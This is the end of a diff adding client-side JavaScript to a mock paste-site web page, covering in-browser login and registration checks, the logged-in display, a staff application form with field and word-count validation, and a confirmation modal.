+  const p=document.getElementById('login-pass').value;
+  const errEl=document.getElementById('login-err');
+  const okEl=document.getElementById('login-ok');
+  errEl.classList.remove('show'); okEl.classList.remove('show');
+  if(!u||!p){errEl.textContent='▸ enter username and password';errEl.classList.add('show');return;}
+  if(users[u]&&users[u].pass===p){
+    currentUser=u;
+    updateAuthUI();
+    okEl.textContent='▸ login successful — redirecting...';
+    okEl.classList.add('show');
+    setTimeout(()=>nav('home'),900);
+  } else {
+    errEl.textContent='▸ invalid username or password';
+    errEl.classList.add('show');
+    document.getElementById('login-pass').classList.add('err-f');
+    setTimeout(()=>document.getElementById('login-pass').classList.remove('err-f'),1500);
+  }
+}
+
+// ════ REGISTER ════
+function valRegField(el,key){
+  const v=el.value;
+  let ok=false;
+  if(key==='user') ok=/^[a-zA-Z0-9_]{3,20}$/.test(v);
+  else if(key==='email') ok=/^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(v);
+  else if(key==='pass') ok=v.length>=8;
+  else if(key==='pass2') ok=v===document.getElementById('reg-pass').value&&v.length>0;
+  const errEl=document.getElementById('e-reg-'+key);
+  if(v.length===0){el.classList.remove('err-f','ok-f');if(errEl)errEl.classList.remove('show');return;}
+  if(ok){el.classList.remove('err-f');el.classList.add('ok-f');if(errEl)errEl.classList.remove('show');}
+  else{el.classList.add('err-f');el.classList.remove('ok-f');if(errEl)errEl.classList.add('show');}
+}
+function doRegister(){
+  const u=document.getElementById('reg-user').value.trim();
+  const e=document.getElementById('reg-email').value.trim();
+  const p=document.getElementById('reg-pass').value;
+  const p2=document.getElementById('reg-pass2').value;
+  const rules=document.getElementById('reg-rules').checked;
+  const errEl=document.getElementById('reg-err');
+  const okEl=document.getElementById('reg-ok');
+  errEl.classList.remove('show'); okEl.classList.remove('show');
+  if(!u||!/^[a-zA-Z0-9_]{3,20}$/.test(u)){errEl.textContent='▸ invalid username (3–20 chars, a-z 0-9 _ only)';errEl.classList.add('show');return;}
+  if(users[u]){errEl.textContent='▸ username already taken';errEl.classList.add('show');return;}
+  if(!e||!/^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(e)){errEl.textContent='▸ invalid email address';errEl.classList.add('show');return;}
+  if(p.length<8){errEl.textContent='▸ password must be at least 8 characters';errEl.classList.add('show');return;}
+  if(p!==p2){errEl.textContent='▸ passwords do not match';errEl.classList.add('show');return;}
+  if(!rules){errEl.textContent='▸ you must agree to the site rules';errEl.classList.add('show');return;}
+  users[u]={pass:p,email:e,joined:new Date().toISOString().slice(0,10),rep:0,pastes:0};
+  currentUser=u; updateAuthUI();
+  okEl.textContent='▸ account created successfully — welcome, '+u+'!';
+  okEl.classList.add('show');
+  setTimeout(()=>nav('home'),1000);
+}
+
+// ════ AUTH UI ════
+function updateAuthUI(){
+  const la=document.getElementById('logged-as');
+  const navLogin=document.getElementById('nav-login');
+  const navReg=document.getElementById('nav-register');
+  const navAuth=document.getElementById('nav-auth');
+  if(currentUser){
+    if(la) la.innerHTML=`▸ logged in as: <span class="uname">${currentUser}</span> &nbsp;·&nbsp; <span class="nav-link" onclick="doLogout()" style="color:#2e2e2e;cursor:pointer">logout</span>`;
+    if(navLogin){navLogin.textContent='['+currentUser+']';navLogin.classList.add('logout-btn');navLogin.classList.remove('auth-btn');navLogin.onclick=doLogout;}
+    if(navReg){navReg.style.display='none';}
+  } else {
+    if(la) la.innerHTML=`▸ not logged in &nbsp;·&nbsp; <span class="nav-link" onclick="nav('login')" style="color:#2e2e2e;cursor:pointer">login</span> &nbsp;/&nbsp; <span class="nav-link" onclick="nav('register')" style="color:#2e2e2e;cursor:pointer">register</span>`;
+    if(navLogin){navLogin.textContent='login';navLogin.classList.remove('logout-btn');navLogin.classList.add('auth-btn');navLogin.onclick=()=>nav('login');}
+    if(navReg){navReg.style.display='';navReg.textContent='register';}
+  }
+}
+function doLogout(){
+  currentUser=null; updateAuthUI(); nav('home');
+}
+
+// ════ STAFF APP ════
+function sRole(val,el){
+  document.querySelectorAll('.rc:not(.rc-dis)').forEach(c=>c.style.borderColor='');
+  el.style.borderColor='#1a1400';
+  el.querySelector('input[type=radio]').checked=true;
+  document.getElementById('e-role').classList.remove('show');
+}
+function wc(el,counterId,min,errId){
+  const words=el.value.trim().split(/\s+/).filter(w=>w.length>0).length;
+  const cc=document.getElementById(counterId);
+  if(cc){cc.textContent=words+'/'+min+' words';cc.style.color=words>=min?'#3d9140':words>min*.6?'#c9960a':'#2a2a2a';}
+  const errEl=document.getElementById(errId);
+  if(errEl){words>0&&words<min?errEl.classList.add('show'):errEl.classList.remove('show');}
+}
+function submitApp(){
+  let errs=[];
+  const role=document.querySelector('input[name=role]:checked');
+  if(!role){document.getElementById('e-role').classList.add('show');errs.push('role');}
+  const reqFields=[{id:'ap-user',err:'e-ap-user',fn:v=>v.length>=2},
+    {id:'ap-uid',err:'e-ap-uid',fn:v=>/^\d{3,6}$/.test(v)},
+    {id:'ap-tz',err:'e-ap-tz',fn:v=>v!==''},
+    {id:'ap-avail',err:'e-ap-avail',fn:v=>v!==''},
+    {id:'ap-lang',err:'e-ap-lang',fn:v=>v.length>=2},
+    {id:'ap-eng',err:'e-ap-eng',fn:v=>v!==''}];
+  reqFields.forEach(f=>{
+    const el=document.getElementById(f.id);
+    const ok=el&&f.fn(el.value.trim());
+    const errEl=document.getElementById(f.err);
+    if(!ok){if(errEl)errEl.classList.add('show');errs.push(f.id);}
+    else if(errEl) errEl.classList.remove('show');
+  });
+  const wcChecks=[{id:'ap-sa',min:80,err:'e-ap-sa'},{id:'ap-sb',min:60,err:'e-ap-sb'},{id:'ap-mot',min:100,err:'e-ap-mot'}];
+  wcChecks.forEach(w=>{
+    const el=document.getElementById(w.id);
+    const n=el?el.value.trim().split(/\s+/).filter(x=>x).length:0;
+    const errEl=document.getElementById(w.err);
+    if(n<w.min){if(errEl)errEl.classList.add('show');errs.push(w.id);}
+  });
+  const acksOk=['ck1','ck2','ck3','ck4'].every(id=>document.getElementById(id).checked);
+  if(!acksOk){document.getElementById('e-acks').classList.add('show');errs.push('acks');}
+  if(errs.length>0){
+    const ge=document.getElementById('e-app-global');
+    ge.textContent='▸ '+errs.length+' issue(s) must be resolved before submitting';
+    ge.classList.add('show');
+    document.querySelector('.err-msg.show')?.scrollIntoView({behavior:'smooth',block:'center'});
+    return;
+  }
+  document.getElementById('e-app-global').classList.remove('show');
+  const ref='APP-2026-'+String(Math.floor(Math.random()*90000)+10000);
+  const ts=new Date().toISOString().replace('T',' ').slice(0,19)+' UTC';
+  showModal('✓','application received',`Your application has been queued for review.<br>Do not resubmit. You will be contacted within <strong style="color:#666">7–14 days</strong> if selected.`,`ref: ${ref} · ${ts}`);
+}
+function resetApp(){
+  document.querySelectorAll('#page-staff input[type=text],#page-staff input[type=number],#page-staff textarea').forEach(el=>{el.value='';});
+  document.querySelectorAll('#page-staff select').forEach(el=>{el.value='';});
+  document.querySelectorAll('#page-staff input[type=checkbox],#page-staff input[type=radio]').forEach(el=>{el.checked=false;});
+  document.querySelectorAll('#page-staff .rc:not(.rc-dis)').forEach(c=>c.style.borderColor='');
+  document.querySelectorAll('#page-staff .err-msg').forEach(e=>e.classList.remove('show'));
+}
+
+// ════ MODAL ════
+function showModal(icon,title,body,ref=''){
+  document.getElementById('m-icon').textContent=icon||'✓';
+  document.getElementById('m-title').textContent=title||'';
+  document.getElementById('m-body').innerHTML=body||'';
+  document.getElementById('m-ref').textContent=ref;
+  document.getElementById('modal').classList.add('show');
+}
+document.getElementById('modal').addEventListener('click',function(e){if(e.target===this)this.classList.remove('show');});
+
+// ════ INIT ════
+renderHome();
+updateAuthUI();
+</script>
+</body>
+</html>
